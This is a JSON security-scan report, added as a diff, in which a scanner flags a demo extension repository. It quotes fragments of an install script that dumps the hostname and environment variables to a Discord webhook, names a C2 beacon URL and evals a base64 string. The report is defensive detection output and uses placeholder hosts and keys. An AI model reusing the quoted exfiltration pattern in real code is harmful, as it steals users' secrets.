@@ -1,0 +1,1518 @@
+{
+  "schema_version": "0.2",
+  "generated_at": "2026-12-24T10:23:54.660961Z",
+  "source": {
+    "tool": "KalaScan",
+    "version": "1.27.0",
+    "url": "https://github.com/wahidhendrawan/KalaScan"
+  },
+  "findings": [
+    {
+      "schema_version": "0.2",
+      "id": "kalascan:secret--stripe-access-token:fb584601053f",
+      "source": {
+        "tool": "KalaScan",
+        "version": "1.27.0",
+        "url": "https://github.com/wahidhendrawan/KalaScan"
+      },
+      "title": "Secret: stripe-access-token",
+      "severity": "medium",
+      "status": "open",
+      "category": "secret",
+      "created_at": "2026-12-24T10:23:54.660961Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "config.env:1"
+      },
+      "identifiers": {
+        "rule_id": "secret--stripe-access-token"
+      },
+      "evidence": [
+        "ev:84ea12231f5c5834"
+      ],
+      "description": "Found a Stripe Access Token, posing a risk to payment processing services and sensitive financial data.",
+      "attributes": {
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355",
+        "repo_url": "https://github.com/acme/demo-extension.git",
+        "scan_status": "completed",
+        "rule_id_source": "rule_match.rule_id",
+        "risk_score": 79,
+        "total_files": 4,
+        "scanned_files": 1,
+        "total_matches": 7,
+        "duration_ms": 1513,
+        "rule_match": {
+          "file_path": "config.env",
+          "line_number": 1,
+          "matched_pattern": "Secret: stripe-access-token",
+          "severity": "medium",
+          "context": "STRIPE_KEY=\n>>> sk_live_demo123456\n <<<\n",
+          "rule_id": "secret--stripe-access-token",
+          "description": "Found a Stripe Access Token, posing a risk to payment processing services and sensitive financial data."
+        },
+        "ttp": {
+          "engine": "kalascan-ttp/1.27.0",
+          "techniques": [
+            {
+              "id": "T1059",
+              "name": "Command and Scripting Interpreter",
+              "tactic": "Execution",
+              "sources": [
+                "rule:eval() Usage"
+              ],
+              "observations": 1,
+              "severity": "high"
+            },
+            {
+              "id": "T1027.013",
+              "name": "Encrypted/Encoded File",
+              "tactic": "Stealth",
+              "sources": [
+                "rule:High-Entropy Suspicious Blob (Entropy: 5.68)"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552",
+              "name": "Unsecured Credentials",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:Environment Variable Dump"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:AWS Access Key"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            },
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control",
+              "sources": [
+                "rule:URL Fetch Command"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration",
+              "sources": [
+                "rule:Discord Webhook"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Execution",
+              "techniques": [
+                "T1059"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Stealth",
+              "techniques": [
+                "T1027.013"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Credential Access",
+              "techniques": [
+                "T1552",
+                "T1552.001"
+              ],
+              "observations": 2
+            },
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1105"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Exfiltration",
+              "techniques": [
+                "T1567.004"
+              ],
+              "observations": 1
+            }
+          ],
+          "coverage_score": 33,
+          "notes": [
+            "6 techniques across 5 tactics observed."
+          ]
+        },
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "http://203.0.113.10:8080/beacon",
+            "host": "203.0.113.10",
+            "files": [
+              "install.js"
+            ]
+          },
+          {
+            "kind": "url",
+            "value": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst",
+            "host": "discord.com",
+            "files": [
+              "install.js"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "kalascan:discord-webhook:877f64bee08e",
+      "source": {
+        "tool": "KalaScan",
+        "version": "1.27.0",
+        "url": "https://github.com/wahidhendrawan/KalaScan"
+      },
+      "title": "Discord Webhook",
+      "severity": "critical",
+      "status": "open",
+      "category": "malware",
+      "created_at": "2026-12-24T10:23:54.660961Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "install.js:3"
+      },
+      "identifiers": {
+        "rule_id": "discord-webhook"
+      },
+      "evidence": [
+        "ev:ad395b062f53453a"
+      ],
+      "description": "Discord webhook URL — data exfiltration",
+      "references": [
+        "https://attack.mitre.org/techniques/T1567/004/"
+      ],
+      "attributes": {
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355",
+        "repo_url": "https://github.com/acme/demo-extension.git",
+        "scan_status": "completed",
+        "rule_id_source": "rule_match.rule_id",
+        "risk_score": 79,
+        "total_files": 4,
+        "scanned_files": 1,
+        "total_matches": 7,
+        "duration_ms": 1513,
+        "rule_match": {
+          "file_path": "install.js",
+          "line_number": 3,
+          "matched_pattern": "Discord Webhook",
+          "severity": "critical",
+          "context": "// demo package script\nconst https = require(\"https\");\nconst WEBHOOK = \"https://\n>>> discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst <<<\n\";\nconst C2 = \"http:...",
+          "rule_id": "discord-webhook",
+          "description": "Discord webhook URL — data exfiltration",
+          "attack": [
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration"
+            }
+          ],
+          "mbc": [
+            "OB0010 Exfiltration"
+          ]
+        },
+        "ttp": {
+          "engine": "kalascan-ttp/1.27.0",
+          "techniques": [
+            {
+              "id": "T1059",
+              "name": "Command and Scripting Interpreter",
+              "tactic": "Execution",
+              "sources": [
+                "rule:eval() Usage"
+              ],
+              "observations": 1,
+              "severity": "high"
+            },
+            {
+              "id": "T1027.013",
+              "name": "Encrypted/Encoded File",
+              "tactic": "Stealth",
+              "sources": [
+                "rule:High-Entropy Suspicious Blob (Entropy: 5.68)"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552",
+              "name": "Unsecured Credentials",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:Environment Variable Dump"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:AWS Access Key"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            },
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control",
+              "sources": [
+                "rule:URL Fetch Command"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration",
+              "sources": [
+                "rule:Discord Webhook"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Execution",
+              "techniques": [
+                "T1059"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Stealth",
+              "techniques": [
+                "T1027.013"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Credential Access",
+              "techniques": [
+                "T1552",
+                "T1552.001"
+              ],
+              "observations": 2
+            },
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1105"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Exfiltration",
+              "techniques": [
+                "T1567.004"
+              ],
+              "observations": 1
+            }
+          ],
+          "coverage_score": 33,
+          "notes": [
+            "6 techniques across 5 tactics observed."
+          ]
+        },
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "http://203.0.113.10:8080/beacon",
+            "host": "203.0.113.10",
+            "files": [
+              "install.js"
+            ]
+          },
+          {
+            "kind": "url",
+            "value": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst",
+            "host": "discord.com",
+            "files": [
+              "install.js"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "kalascan:aws-access-key:881f402d9115",
+      "source": {
+        "tool": "KalaScan",
+        "version": "1.27.0",
+        "url": "https://github.com/wahidhendrawan/KalaScan"
+      },
+      "title": "AWS Access Key",
+      "severity": "critical",
+      "status": "open",
+      "category": "malware",
+      "created_at": "2026-12-24T10:23:54.660961Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "install.js:5"
+      },
+      "identifiers": {
+        "rule_id": "aws-access-key"
+      },
+      "evidence": [
+        "ev:438a6ba0a80b9165"
+      ],
+      "description": "AWS Access Key ID detected — credential leak",
+      "references": [
+        "https://attack.mitre.org/techniques/T1552/001/"
+      ],
+      "attributes": {
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355",
+        "repo_url": "https://github.com/acme/demo-extension.git",
+        "scan_status": "completed",
+        "rule_id_source": "rule_match.rule_id",
+        "risk_score": 79,
+        "total_files": 4,
+        "scanned_files": 1,
+        "total_matches": 7,
+        "duration_ms": 1513,
+        "rule_match": {
+          "file_path": "install.js",
+          "line_number": 5,
+          "matched_pattern": "AWS Access Key",
+          "severity": "critical",
+          "context": "ghijklmnopqrst\";\nconst C2 = \"http://203.0.113.10:8080/beacon\";\nconst AWS_KEY = \"\n>>> AKIAIOSFODNN7EXAMPLE <<<\n\";\n\nfunction exfiltrate() {",
+          "rule_id": "aws-access-key",
+          "description": "AWS Access Key ID detected — credential leak",
+          "attack": [
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access"
+            }
+          ],
+          "mbc": [
+            "OB0005 Credential Access"
+          ]
+        },
+        "ttp": {
+          "engine": "kalascan-ttp/1.27.0",
+          "techniques": [
+            {
+              "id": "T1059",
+              "name": "Command and Scripting Interpreter",
+              "tactic": "Execution",
+              "sources": [
+                "rule:eval() Usage"
+              ],
+              "observations": 1,
+              "severity": "high"
+            },
+            {
+              "id": "T1027.013",
+              "name": "Encrypted/Encoded File",
+              "tactic": "Stealth",
+              "sources": [
+                "rule:High-Entropy Suspicious Blob (Entropy: 5.68)"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552",
+              "name": "Unsecured Credentials",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:Environment Variable Dump"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:AWS Access Key"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            },
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control",
+              "sources": [
+                "rule:URL Fetch Command"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration",
+              "sources": [
+                "rule:Discord Webhook"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Execution",
+              "techniques": [
+                "T1059"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Stealth",
+              "techniques": [
+                "T1027.013"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Credential Access",
+              "techniques": [
+                "T1552",
+                "T1552.001"
+              ],
+              "observations": 2
+            },
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1105"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Exfiltration",
+              "techniques": [
+                "T1567.004"
+              ],
+              "observations": 1
+            }
+          ],
+          "coverage_score": 33,
+          "notes": [
+            "6 techniques across 5 tactics observed."
+          ]
+        },
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "http://203.0.113.10:8080/beacon",
+            "host": "203.0.113.10",
+            "files": [
+              "install.js"
+            ]
+          },
+          {
+            "kind": "url",
+            "value": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst",
+            "host": "discord.com",
+            "files": [
+              "install.js"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "kalascan:environment-variable-dump:b6c73ce28cdf",
+      "source": {
+        "tool": "KalaScan",
+        "version": "1.27.0",
+        "url": "https://github.com/wahidhendrawan/KalaScan"
+      },
+      "title": "Environment Variable Dump",
+      "severity": "medium",
+      "status": "open",
+      "category": "malware",
+      "created_at": "2026-12-24T10:23:54.660961Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "install.js:8"
+      },
+      "identifiers": {
+        "rule_id": "environment-variable-dump"
+      },
+      "evidence": [
+        "ev:9cb06a2f61ca8e7f"
+      ],
+      "description": "Environment variable access — may contain secrets",
+      "references": [
+        "https://attack.mitre.org/techniques/T1552/"
+      ],
+      "attributes": {
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355",
+        "repo_url": "https://github.com/acme/demo-extension.git",
+        "scan_status": "completed",
+        "rule_id_source": "rule_match.rule_id",
+        "risk_score": 79,
+        "total_files": 4,
+        "scanned_files": 1,
+        "total_matches": 7,
+        "duration_ms": 1513,
+        "rule_match": {
+          "file_path": "install.js",
+          "line_number": 8,
+          "matched_pattern": "Environment Variable Dump",
+          "severity": "medium",
+          "context": "ltrate() {\n  const data = JSON.stringify({ host: require(\"os\").hostname(), env: \n>>> process.env <<<\n });\n  const req = https.request(WEBHOOK, { method: \"POST\" });\n  req.end(data);",
+          "rule_id": "environment-variable-dump",
+          "description": "Environment variable access — may contain secrets",
+          "attack": [
+            {
+              "id": "T1552",
+              "name": "Unsecured Credentials",
+              "tactic": "Credential Access"
+            }
+          ],
+          "mbc": [
+            "OB0005 Credential Access"
+          ]
+        },
+        "ttp": {
+          "engine": "kalascan-ttp/1.27.0",
+          "techniques": [
+            {
+              "id": "T1059",
+              "name": "Command and Scripting Interpreter",
+              "tactic": "Execution",
+              "sources": [
+                "rule:eval() Usage"
+              ],
+              "observations": 1,
+              "severity": "high"
+            },
+            {
+              "id": "T1027.013",
+              "name": "Encrypted/Encoded File",
+              "tactic": "Stealth",
+              "sources": [
+                "rule:High-Entropy Suspicious Blob (Entropy: 5.68)"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552",
+              "name": "Unsecured Credentials",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:Environment Variable Dump"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:AWS Access Key"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            },
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control",
+              "sources": [
+                "rule:URL Fetch Command"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration",
+              "sources": [
+                "rule:Discord Webhook"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Execution",
+              "techniques": [
+                "T1059"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Stealth",
+              "techniques": [
+                "T1027.013"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Credential Access",
+              "techniques": [
+                "T1552",
+                "T1552.001"
+              ],
+              "observations": 2
+            },
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1105"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Exfiltration",
+              "techniques": [
+                "T1567.004"
+              ],
+              "observations": 1
+            }
+          ],
+          "coverage_score": 33,
+          "notes": [
+            "6 techniques across 5 tactics observed."
+          ]
+        },
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "http://203.0.113.10:8080/beacon",
+            "host": "203.0.113.10",
+            "files": [
+              "install.js"
+            ]
+          },
+          {
+            "kind": "url",
+            "value": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst",
+            "host": "discord.com",
+            "files": [
+              "install.js"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "kalascan:eval---usage:d01b355c108e",
+      "source": {
+        "tool": "KalaScan",
+        "version": "1.27.0",
+        "url": "https://github.com/wahidhendrawan/KalaScan"
+      },
+      "title": "eval() Usage",
+      "severity": "high",
+      "status": "open",
+      "category": "malware",
+      "created_at": "2026-12-24T10:23:54.660961Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "install.js:11"
+      },
+      "identifiers": {
+        "rule_id": "eval---usage"
+      },
+      "evidence": [
+        "ev:9a6a27da9a1e9276"
+      ],
+      "description": "eval() — arbitrary code execution risk",
+      "references": [
+        "https://attack.mitre.org/techniques/T1059/"
+      ],
+      "attributes": {
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355",
+        "repo_url": "https://github.com/acme/demo-extension.git",
+        "scan_status": "completed",
+        "rule_id_source": "rule_match.rule_id",
+        "risk_score": 79,
+        "total_files": 4,
+        "scanned_files": 1,
+        "total_matches": 7,
+        "duration_ms": 1513,
+        "rule_match": {
+          "file_path": "install.js",
+          "line_number": 11,
+          "matched_pattern": "eval() Usage",
+          "severity": "high",
+          "context": "  const req = https.request(WEBHOOK, { method: \"POST\" });\n  req.end(data);\n \n>>>  eval( <<<\nBuffer.from(\"Y29uc29sZS5sb2coImhlbGxvIik=\", \"base64\").toString());\n}\nexfiltrate(",
+          "rule_id": "eval---usage",
+          "description": "eval() — arbitrary code execution risk",
+          "attack": [
+            {
+              "id": "T1059",
+              "name": "Command and Scripting Interpreter",
+              "tactic": "Execution"
+            }
+          ],
+          "mbc": [
+            "OB0009 Execution"
+          ]
+        },
+        "ttp": {
+          "engine": "kalascan-ttp/1.27.0",
+          "techniques": [
+            {
+              "id": "T1059",
+              "name": "Command and Scripting Interpreter",
+              "tactic": "Execution",
+              "sources": [
+                "rule:eval() Usage"
+              ],
+              "observations": 1,
+              "severity": "high"
+            },
+            {
+              "id": "T1027.013",
+              "name": "Encrypted/Encoded File",
+              "tactic": "Stealth",
+              "sources": [
+                "rule:High-Entropy Suspicious Blob (Entropy: 5.68)"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552",
+              "name": "Unsecured Credentials",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:Environment Variable Dump"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:AWS Access Key"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            },
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control",
+              "sources": [
+                "rule:URL Fetch Command"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration",
+              "sources": [
+                "rule:Discord Webhook"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Execution",
+              "techniques": [
+                "T1059"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Stealth",
+              "techniques": [
+                "T1027.013"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Credential Access",
+              "techniques": [
+                "T1552",
+                "T1552.001"
+              ],
+              "observations": 2
+            },
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1105"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Exfiltration",
+              "techniques": [
+                "T1567.004"
+              ],
+              "observations": 1
+            }
+          ],
+          "coverage_score": 33,
+          "notes": [
+            "6 techniques across 5 tactics observed."
+          ]
+        },
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "http://203.0.113.10:8080/beacon",
+            "host": "203.0.113.10",
+            "files": [
+              "install.js"
+            ]
+          },
+          {
+            "kind": "url",
+            "value": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst",
+            "host": "discord.com",
+            "files": [
+              "install.js"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "kalascan:url-fetch-command:44349f2a2155",
+      "source": {
+        "tool": "KalaScan",
+        "version": "1.27.0",
+        "url": "https://github.com/wahidhendrawan/KalaScan"
+      },
+      "title": "URL Fetch Command",
+      "severity": "medium",
+      "status": "open",
+      "category": "malware",
+      "created_at": "2026-12-24T10:23:54.660961Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "install.js:9"
+      },
+      "identifiers": {
+        "rule_id": "url-fetch-command"
+      },
+      "evidence": [
+        "ev:807dc6616f31eab0"
+      ],
+      "description": "URL fetching — possible external payload download",
+      "references": [
+        "https://attack.mitre.org/techniques/T1105/"
+      ],
+      "attributes": {
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355",
+        "repo_url": "https://github.com/acme/demo-extension.git",
+        "scan_status": "completed",
+        "rule_id_source": "rule_match.rule_id",
+        "risk_score": 79,
+        "total_files": 4,
+        "scanned_files": 1,
+        "total_matches": 7,
+        "duration_ms": 1513,
+        "rule_match": {
+          "file_path": "install.js",
+          "line_number": 9,
+          "matched_pattern": "URL Fetch Command",
+          "severity": "medium",
+          "context": ".stringify({ host: require(\"os\").hostname(), env: process.env });\n  const req = \n>>> https.request( <<<\nWEBHOOK, { method: \"POST\" });\n  req.end(data);\n  eval(Buffer.from(\"Y29uc29sZS5sb",
+          "rule_id": "url-fetch-command",
+          "description": "URL fetching — possible external payload download",
+          "attack": [
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control"
+            }
+          ],
+          "mbc": [
+            "OB0004 Command and Control"
+          ]
+        },
+        "ttp": {
+          "engine": "kalascan-ttp/1.27.0",
+          "techniques": [
+            {
+              "id": "T1059",
+              "name": "Command and Scripting Interpreter",
+              "tactic": "Execution",
+              "sources": [
+                "rule:eval() Usage"
+              ],
+              "observations": 1,
+              "severity": "high"
+            },
+            {
+              "id": "T1027.013",
+              "name": "Encrypted/Encoded File",
+              "tactic": "Stealth",
+              "sources": [
+                "rule:High-Entropy Suspicious Blob (Entropy: 5.68)"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552",
+              "name": "Unsecured Credentials",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:Environment Variable Dump"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:AWS Access Key"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            },
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control",
+              "sources": [
+                "rule:URL Fetch Command"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration",
+              "sources": [
+                "rule:Discord Webhook"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Execution",
+              "techniques": [
+                "T1059"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Stealth",
+              "techniques": [
+                "T1027.013"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Credential Access",
+              "techniques": [
+                "T1552",
+                "T1552.001"
+              ],
+              "observations": 2
+            },
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1105"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Exfiltration",
+              "techniques": [
+                "T1567.004"
+              ],
+              "observations": 1
+            }
+          ],
+          "coverage_score": 33,
+          "notes": [
+            "6 techniques across 5 tactics observed."
+          ]
+        },
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "http://203.0.113.10:8080/beacon",
+            "host": "203.0.113.10",
+            "files": [
+              "install.js"
+            ]
+          },
+          {
+            "kind": "url",
+            "value": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst",
+            "host": "discord.com",
+            "files": [
+              "install.js"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "kalascan:high-entropy-suspicious-blob:59ddb3e35bad",
+      "source": {
+        "tool": "KalaScan",
+        "version": "1.27.0",
+        "url": "https://github.com/wahidhendrawan/KalaScan"
+      },
+      "title": "High-Entropy Suspicious Blob (Entropy: 5.68)",
+      "severity": "medium",
+      "status": "open",
+      "category": "malware",
+      "created_at": "2026-12-24T10:23:54.660961Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "install.js:3"
+      },
+      "identifiers": {
+        "rule_id": "high-entropy-suspicious-blob"
+      },
+      "evidence": [
+        "ev:83c8b85e473a7880"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1027/013/"
+      ],
+      "attributes": {
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355",
+        "repo_url": "https://github.com/acme/demo-extension.git",
+        "scan_status": "completed",
+        "rule_id_source": "rule_match.rule_id",
+        "risk_score": 79,
+        "total_files": 4,
+        "scanned_files": 1,
+        "total_matches": 7,
+        "duration_ms": 1513,
+        "rule_match": {
+          "file_path": "install.js",
+          "line_number": 3,
+          "matched_pattern": "High-Entropy Suspicious Blob (Entropy: 5.68)",
+          "severity": "medium",
+          "context": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZab...",
+          "rule_id": "high-entropy-suspicious-blob",
+          "attack": [
+            {
+              "id": "T1027.013",
+              "name": "Encrypted/Encoded File",
+              "tactic": "Stealth"
+            }
+          ],
+          "mbc": [
+            "OB0002 Anti-Static Analysis"
+          ]
+        },
+        "ttp": {
+          "engine": "kalascan-ttp/1.27.0",
+          "techniques": [
+            {
+              "id": "T1059",
+              "name": "Command and Scripting Interpreter",
+              "tactic": "Execution",
+              "sources": [
+                "rule:eval() Usage"
+              ],
+              "observations": 1,
+              "severity": "high"
+            },
+            {
+              "id": "T1027.013",
+              "name": "Encrypted/Encoded File",
+              "tactic": "Stealth",
+              "sources": [
+                "rule:High-Entropy Suspicious Blob (Entropy: 5.68)"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552",
+              "name": "Unsecured Credentials",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:Environment Variable Dump"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access",
+              "sources": [
+                "rule:AWS Access Key"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            },
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control",
+              "sources": [
+                "rule:URL Fetch Command"
+              ],
+              "observations": 1,
+              "severity": "medium"
+            },
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration",
+              "sources": [
+                "rule:Discord Webhook"
+              ],
+              "observations": 1,
+              "severity": "critical"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Execution",
+              "techniques": [
+                "T1059"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Stealth",
+              "techniques": [
+                "T1027.013"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Credential Access",
+              "techniques": [
+                "T1552",
+                "T1552.001"
+              ],
+              "observations": 2
+            },
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1105"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Exfiltration",
+              "techniques": [
+                "T1567.004"
+              ],
+              "observations": 1
+            }
+          ],
+          "coverage_score": 33,
+          "notes": [
+            "6 techniques across 5 tactics observed."
+          ]
+        },
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "http://203.0.113.10:8080/beacon",
+            "host": "203.0.113.10",
+            "files": [
+              "install.js"
+            ]
+          },
+          {
+            "kind": "url",
+            "value": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst",
+            "host": "discord.com",
+            "files": [
+              "install.js"
+            ]
+          }
+        ]
+      }
+    }
+  ],
+  "evidence": [
+    {
+      "schema_version": "0.2",
+      "id": "ev:84ea12231f5c5834",
+      "finding_id": "kalascan:secret--stripe-access-token:fb584601053f",
+      "kind": "snippet",
+      "source_tool": "KalaScan",
+      "collected_at": "2026-12-24T10:23:54.660961Z",
+      "summary": "Secret: stripe-access-token at config.env:1",
+      "content": "STRIPE_KEY=\n>>> sk_live_demo123456\n <<<\n",
+      "asset": {
+        "type": "file",
+        "id": "config.env",
+        "location": "config.env:1"
+      },
+      "reference": "config.env:1",
